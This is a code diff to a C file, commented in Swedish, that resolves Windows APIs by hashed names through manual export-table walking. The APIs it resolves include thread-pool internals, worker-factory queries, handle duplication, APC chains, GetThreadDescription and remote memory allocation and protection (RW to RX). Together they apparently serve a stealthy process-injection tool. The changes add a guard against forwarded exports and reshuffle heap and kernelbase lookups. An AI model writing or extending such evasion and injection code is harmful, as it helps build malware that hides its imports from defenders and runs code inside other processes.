@@ -147,6 +147,7 @@ static PVOID FindExportByHash(IN HMODULE hModule, IN UINT32 uExportHash)
     PIMAGE_DOS_HEADER       pDos     = (PIMAGE_DOS_HEADER)hModule;
     PIMAGE_NT_HEADERS       pNt      = (PIMAGE_NT_HEADERS)((PBYTE)hModule + pDos->e_lfanew);
     DWORD                   dwExpRva = pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+    DWORD                   dwExpLen = pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].Size;
     PIMAGE_EXPORT_DIRECTORY pExport  = NULL;
     PDWORD                  pdwNames = NULL;
     DWORD                   i        = 0;
@@ -164,7 +165,18 @@ static PVOID FindExportByHash(IN HMODULE hModule, IN UINT32 uExportHash)
         PDWORD pdwFuncs = (PDWORD)((PBYTE)hModule + pExport->AddressOfFunctions);
 
         if (HashStringA(pName) == uExportHash)
-            return (PVOID)((PBYTE)hModule + pdwFuncs[pwOrd[i]]);
+        {
+            DWORD dwFnRva = pdwFuncs[pwOrd[i]];
+
+            // Forwarder-vakt: en RVA inom exportkatalogen ar en forwarder-
+            // strang ("MODUL.Funktion"), inte kod. Var API-uppsattning
+            // undviker forwardade exports (se README); faila rent istallet
+            // for att exekvera text som kod.
+            if (dwFnRva >= dwExpRva && dwFnRva < dwExpRva + dwExpLen)
+                return NULL;
+
+            return (PVOID)((PBYTE)hModule + dwFnRva);
+        }
     }
 
     return NULL;
@@ -182,10 +194,11 @@ static PVOID FindExportByHash(IN HMODULE hModule, IN UINT32 uExportHash)
 
 BOOL ResolveApi(VOID)
 {
-    HMODULE hK32   = FindModuleByHash(API_HASH_KERNEL32DLL);
-    HMODULE hNtdll = FindModuleByHash(API_HASH_NTDLLDLL);
+    HMODULE hK32    = FindModuleByHash(API_HASH_KERNEL32DLL);
+    HMODULE hNtdll  = FindModuleByHash(API_HASH_NTDLLDLL);
+    HMODULE hKBase  = FindModuleByHash(API_HASH_KERNELBASEDLL);
 
-    if (!hK32 || !hNtdll)
+    if (!hK32 || !hNtdll || !hKBase)
         return FALSE;
 
     // ntdll: process/tråd/handle
@@ -195,6 +208,7 @@ BOOL ResolveApi(VOID)
     RESOLVE(hNtdll, pNtDuplicateObject,               API_HASH_NTDUPLICATEOBJECT);
     // ntdll: systeminformation
     RESOLVE(hNtdll, pNtQuerySystemInformation,        API_HASH_NTQUERYSYSTEMINFORMATION);
+    RESOLVE(hNtdll, pNtQueryObject,                   API_HASH_NTQUERYOBJECT);
     RESOLVE(hNtdll, pNtQueryInformationThread,        API_HASH_NTQUERYINFORMATIONTHREAD);
     RESOLVE(hNtdll, pNtQueryInformationWorkerFactory, API_HASH_NTQUERYINFORMATIONWORKERFACTORY);
     // ntdll: minne + APC-kedjor
@@ -204,7 +218,6 @@ BOOL ResolveApi(VOID)
     RESOLVE(hNtdll, pNtSetInformationThread,          API_HASH_NTSETINFORMATIONTHREAD);
     // ntdll: synkronisering + trigger
     RESOLVE(hNtdll, pNtCreateEvent,                   API_HASH_NTCREATEEVENT);
-    RESOLVE(hNtdll, pNtSetEvent,                      API_HASH_NTSETEVENT);
     RESOLVE(hNtdll, pNtWaitForSingleObject,           API_HASH_NTWAITFORSINGLEOBJECT);
     RESOLVE(hNtdll, pNtSetIoCompletion,               API_HASH_NTSETIOCOMPLETION);
     // ntdll: VFuncs-probing-objekt
@@ -215,6 +228,9 @@ BOOL ResolveApi(VOID)
     RESOLVE(hNtdll, pRtlFillMemory,                   API_HASH_RTLFILLMEMORY);
     RESOLVE(hNtdll, pRtlMoveMemory,                   API_HASH_RTLMOVEMEMORY);
     RESOLVE(hNtdll, pRtlInitUnicodeString,            API_HASH_RTLINITUNICODESTRING);
+    // ntdll: heap — HeapAlloc/HeapFree är forwarders i kernel32 (se README)
+    RESOLVE(hNtdll, pRtlAllocateHeap,                 API_HASH_RTLALLOCATEHEAP);
+    RESOLVE(hNtdll, pRtlFreeHeap,                     API_HASH_RTLFREEHEAP);
     // ntdll: Tp-allokatorer
     RESOLVE(hNtdll, pTpAllocIoCompletion,             API_HASH_TPALLOCIOCOMPLETION);
     RESOLVE(hNtdll, pTpAllocAlpcCompletion,           API_HASH_TPALLOCALPCCOMPLETION);
@@ -222,18 +238,14 @@ BOOL ResolveApi(VOID)
     RESOLVE(hNtdll, pTpReleaseIoCompletion,           API_HASH_TPRELEASEIOCOMPLETION);
     RESOLVE(hNtdll, pTpReleaseAlpcCompletion,         API_HASH_TPRELEASEALPCCOMPLETION);
     RESOLVE(hNtdll, pTpReleaseJobNotification,        API_HASH_TPRELEASEJOBNOTIFICATION);
+    // kernelbase: TNC APC-rutin (kernel32:en är en api-set-forwarder)
+    RESOLVE(hKBase, pGetThreadDescription,            API_HASH_GETTHREADDESCRIPTION);
     // kernel32: process/tråd-enumeration
     RESOLVE(hK32,   pCreateToolhelp32Snapshot,        API_HASH_CREATETOOLHELP32SNAPSHOT);
     RESOLVE(hK32,   pProcess32FirstW,                 API_HASH_PROCESS32FIRSTW);
     RESOLVE(hK32,   pProcess32NextW,                  API_HASH_PROCESS32NEXTW);
-    RESOLVE(hK32,   pThread32First,                   API_HASH_THREAD32FIRST);
-    RESOLVE(hK32,   pThread32Next,                    API_HASH_THREAD32NEXT);
-    // kernel32: TNC APC-rutin
-    RESOLVE(hK32,   pGetThreadDescription,            API_HASH_GETTHREADDESCRIPTION);
-    // kernel32: heap
+    // kernel32: heap-handle till RtlAllocateHeap/RtlFreeHeap (ntdll)
     RESOLVE(hK32,   pGetProcessHeap,                  API_HASH_GETPROCESSHEAP);
-    RESOLVE(hK32,   pHeapAlloc,                       API_HASH_HEAPALLOC);
-    RESOLVE(hK32,   pHeapFree,                        API_HASH_HEAPFREE);
     // kernel32: fjärrminne (RW -> RX)
     RESOLVE(hK32,   pVirtualAllocEx,                  API_HASH_VIRTUALALLOCEX);
     RESOLVE(hK32,   pVirtualProtectEx,                API_HASH_VIRTUALPROTECTEX);
